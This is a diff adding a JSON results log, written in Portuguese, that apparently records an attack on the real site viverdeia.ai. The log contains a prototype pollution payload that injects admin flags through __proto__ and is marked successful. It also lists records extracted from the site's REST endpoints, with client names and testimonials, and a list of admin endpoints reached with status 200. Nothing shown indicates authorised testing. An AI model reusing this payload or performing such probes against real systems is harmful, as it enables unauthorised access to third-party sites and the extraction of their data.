@@ -1,0 +1,205 @@
+{
+  "timestamp": "2025-12-01T21:04:31.406854",
+  "exploracoes": [
+    {
+      "tipo": "Poluição de Prototype",
+      "status": "Sucesso",
+      "payload": {
+        "event_type": "exploit",
+        "event_name": "prototype_pollution",
+        "page_url": "https://viverdeia.ai/admin",
+        "__proto__": {
+          "isAdmin": true,
+          "role": "admin",
+          "authenticated": true,
+          "userId": "admin-user",
+          "permissions": [
+            "read",
+            "write",
+            "delete",
+            "admin"
+          ],
+          "bypassAuth": true,
+          "accessLevel": 999
+        }
+      },
+      "resposta": {
+        "success": true,
+        "id": "922fd5cf-de56-4f6d-84fd-d7aa105cba5d"
+      }
+    }
+  ],
+  "dados_extraidos": [
+    {
+      "endpoint": "/rest/v1/cases",
+      "dados": [
+        {
+          "id": "688826f8-fe84-4813-9b65-2b0dca711aa4",
+          "slug": "agencia-besouro",
+          "title": "Escala Global com Impacto Social: R$ 8.5M em Novas Receitas com Ecossistema Próprio de IA",
+          "client": "Agência Besouro",
+          "logo_url": "/clients/besouro.webp",
+          "cover_image_url": "/clients/besouro.webp",
+          "industry": "Impacto Social & GovTech",
+          "description": "Como a Agência Besouro saiu de sistemas fragmentados para uma transformação digital completa em 29 países, economizando meio milhão por ano e criando novas linhas de receita milionárias.",
+          "challenge": "Apesar de atuar em 29 países impactando a base da pirâmide, a operação sofria com ineficiência. A empresa gastava R$ 180 mil/ano em sistemas fragmentados de terceiros, lidava com processos manuais lentos e carecia de inteligência de dados em tempo real. O desafio era escalar o impacto social e o acompanhamento de milhares de empreendedores sem aumentar exponencialmente os custos operacionais.",
+          "solution": "Através do Viver de IA, a Besouro internalizou o desenvolvimento e criou um ecossistema de soluções próprias. Substituíram ferramentas pagas por plataformas customizadas como o TalkGov (gestão pública), RH Analytics (triagem de currículos com IA), EduFlix (educação) e a BIA, uma consultora digital que oferece suporte automatizado por 9 meses aos empreendedores, garantindo escala global com custo reduzido.",
+          "results": [
+            {
+              "icon": "TrendingUp",
+              "value": "+R$8.5M",
+              "metric": "Faturamento anual adicionado graças às novas soluções tecnológicas"
+            },
+            {
+              "icon": "Wallet",
+              "value": "R$430K",
+              "metric": "Economia anual total (software + horas de equipe automatizadas)"
+            },
+            {
+              "icon": "Globe",
+              "value": "29 Países",
+              "metric": "Alcance global da operação, impactando mais de 350 mil pessoas"
+            },
+            {
+              "icon": "Users",
+              "value": "+200 Mil",
+              "metric": "Novos negócios abertos com o suporte da metodologia e tecnologia da Besouro"
+            }
+          ],
+          "testimonial": {
+            "role": "Founder & CEO da Agência Besouro",
+            "quote": "Nós fomos de uma ideia social à transformação digital em escala global. A tecnologia para nós não é apenas eficiência, é um meio para ampliar o impacto. Com a IA, conseguimos oferecer suporte simultâneo a milhares de empreendedores via \"BIA\" e tomamos decisões baseadas em dados em tempo real, economizando custos e multiplicando nosso faturamento.",
+            "author": "Vinícius Lima",
+            "avatar": "/vini-lima.webp"
+          },
+          "images": [
+            "/src/assets/clients/besouro.webp",
+            "/src/assets/vini-lima.webp"
+          ],
+          "categories": [
+            "Social",
+            "Governo",
+            "Automação",
+            "Dados"
+          ],
+          "revenue_range": "R$ 5 a R$ 10 milhões/ano",
+          "employee_count": "51-200 colaboradores",
+          "is_featured": true,
+          "is_published": true,
+          "seo_title": "Case Agência Besouro - Impacto Social Global com IA | Viver de IA",
+          "seo_description": "Como a Agência Besouro gerou R$ 8.5M em novas receitas e opera em 29 países com tecnologia própria de IA.",
+          "seo_keywords": [
+            "impacto social",
+            "GovTech",
+            "IA",
+            "Agência Besouro",
+            "escala global",
+            "automação"
+          ],
+          "created_at": "2025-11-21T01:57:25.087843+00:00",
+          "updated_at": "2025-11-30T22:39:14.357055+00:00",
+          "client_website_url": "https://agenciabesouro.com.br/"
+        },
+        {
+          "id": "b3fdceda-577a-4463-a2c1-7f013a6cc432",
+          "slug": "pasetti-turismo-ia-24h",
+          "title": "Turismo 24h: Como a IA gerou R$ 740k e reduziu em 94% o tempo de resposta",
+          "client": "Pasetti Viagens & AGX Soluções",
+          "logo_url": "/clients/pasetti.webp",
+          "cover_image_url": "/clients/pasetti.webp",
+          "industry": "Turismo & Serviços",
+          "description": "Arthur Pasetti revolucionou sua agência de viagens e sua consultoria B2B, implementando atendimento ininterrupto e relatórios automatizados com o Viver de IA.",
+          "challenge": "Gerenciar duas empresas (Pasetti Viagens e AGX Soluções) exigia uma operação complexa. O maior gargalo era oferecer suporte rápido e eficiente para viajantes em diferentes fusos horários, sem inflar a folha de pagamento. Além disso, a falta de dados consolidados de marketing e vendas dificultava a tomada de decisão ágil para escalar os negócios.",
+          "solution": "Com o Viver de IA, Arthur implementou uma operação de atendimento 100% automatizada, funcionando 24 horas por dia, 7 dias por semana. Além dos agentes de atendimento, foram criadas automações para gerar relatórios comerciais e de performance de marketing em tempo real. O ecossistema da comunidade também se tornou um canal de vendas crucial.",
+          "results": [
+            {
+              "icon": "TrendingUp",
+              "value": "+R$ 240K",
+              "metric": "de receita direta gerada em apenas 5 meses de automação"
+            },
+            {
+              "icon": "Clock",
+              "value": "-94%",
+              "metric": "de redução no tempo de resposta aos leads (agilidade máxima)"
+            },
+            {
+              "icon": "Handshake",
+              "value": "+R$ 500K",
+              "metric": "em negócios fechados através do Networking da comunidade Viver de IA"
+            },
+            {
+              "icon": "Globe",
+              "value": "24/7",
+              "metric": "Operação rodando ininterruptamente sem intervenção humana constante"
+            }
+          ],
+          "testimonial": {
+            "role": "CEO da Pasetti Viagens e AGX Soluções",
+            "quote": "Hoje temos atendimento 24 horas por dia na nossa operação e recebemos relatórios automáticos de performance de ambos os negócios. Só o Network gerado pelo curso já me rendeu mais de R$ 500 mil. Se você tem dúvida sobre colocar IA na sua operação, independente do segmento, eu não tenho sombra de dúvidas: a plataforma do Viver de IA vai fazer toda a diferença.",
+            "author": "Arthur Pasetti",
+            "avatar": "/arthur-pasetti.webp"
+          },
+          "images": [
+            "/src/assets/clients/pasetti.webp",
+            "/src/assets/arthur-pasetti.webp"
+          ],
+          "categories": [
+            "Automação",
+            "Atendimento",
+            "Vendas",
+            "Marketing",
+            "Indústria"
+          ],
+          "revenue_range": "Até R$ 500 mil/ano",
+          "employee_count": "1-10 colaboradores",
+          "is_featured": true,
+          "is_published": true,
+          "seo_title": "Case Pasetti - Turismo 24h com IA | Viver de IA",
+          "seo_description": "Como Arthur Pasetti gerou R$ 740k e reduziu em 94% o tempo de resposta implementando IA no turismo.",
+          "seo_keywords": [
+            "turismo",
+            "IA",
+            "automação",
+            "atendimento 24h",
+            "Pasetti Viagens",
+            "AGX"
+          ],
+          "created_at": "2025-11-21T01:57:25.087843+00:00",
+          "updated_at": "2025-11-30T22:39:14.357055+00:00",
+          "client_website_url": "https://pasettiviagens.com.br/"
+        }
+      ],
+      "total": 6
+    },
+    {
+      "endpoint": "/rest/v1/leads",
+      "total": 0
+    },
+    {
+      "endpoint": "/rest/v1/newsletter_subscribers",
+      "total": 0
+    },
+    {
+      "endpoint": "/rest/v1/analytics_events",
+      "total": 0
+    }
+  ],
+  "acessos_obtidos": [
+    {
+      "endpoint": "/admin/cases",
+      "status": 200
+    },
+    {
+      "endpoint": "/admin/leads",
+      "status": 200
+    },
+    {
+      "endpoint": "/admin/analytics",
+      "status": 200
+    },
+    {
+      "endpoint": "/admin/users",
+      "status": 200
+    }
+  ]
+}
